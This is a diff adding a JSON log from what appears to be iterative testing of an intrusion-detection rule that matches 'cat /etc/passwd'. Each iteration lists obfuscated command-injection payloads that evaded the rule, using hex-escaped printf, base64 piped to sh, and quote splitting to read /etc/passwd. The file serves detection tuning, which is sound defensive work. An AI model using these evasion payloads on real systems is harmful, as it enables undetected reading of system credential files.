@@ -1,0 +1,32 @@
+[
+    {
+        "iteration": 1,
+        "rule": "alert tcp any any -> any any (msg:\"ET EXPLOIT Possible Command Injection Attempt\"; flow:to_server,established; content:\"cat /etc/passwd\"; fast_pattern; nocase; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "echo '$(printf \"\\x63\\x61\\x74\\x20\\x2f\\x65\\x74\\x63\\x2f\\x70\\x61\\x73\\x73\\x77\\x64\")' | $0",
+            "{ echo,Y2F0IC9ldGMvcGFzc3dk,|,base64,-d,|,sh;} | tr ',' '\\n' | xargs"
+        ],
+        "timestamp": "2026-03-08T02:27:32.206242"
+    },
+    {
+        "iteration": 2,
+        "rule": "alert tcp any any -> any any (msg:\"ET EXPLOIT Possible Command Injection Attempt\"; flow:to_server,established; content:\"cat /etc/passwd\"; fast_pattern; nocase; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "echo '$(printf \"\\x63\\x61\\x74\\x20\\x2f\\x65\\x74\\x63\\x2f\\x70\\x61\\x73\\x73\\x77\\x64\")' | $0",
+            "{ echo,Y2F0IC9ldGMvcGFzc3dk,|,base64,-d,|,sh;} | tr ',' '\\n' | xargs -I{} bash -c \"{}\""
+        ],
+        "timestamp": "2026-03-08T02:27:42.707779"
+    },
+    {
+        "iteration": 3,
+        "rule": "alert tcp any any -> any any (msg:\"ET EXPLOIT Possible Command Injection Attempt\"; flow:to_server,established; content:\"cat /etc/passwd\"; fast_pattern; nocase; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "echo 'c'\\''at /etc/passwd' | sh",
+            "echo '$(printf \"\\x63\\x61\\x74\") /etc/passwd' | sh"
+        ],
+        "timestamp": "2026-03-08T02:27:59.521648"
+    }
+]
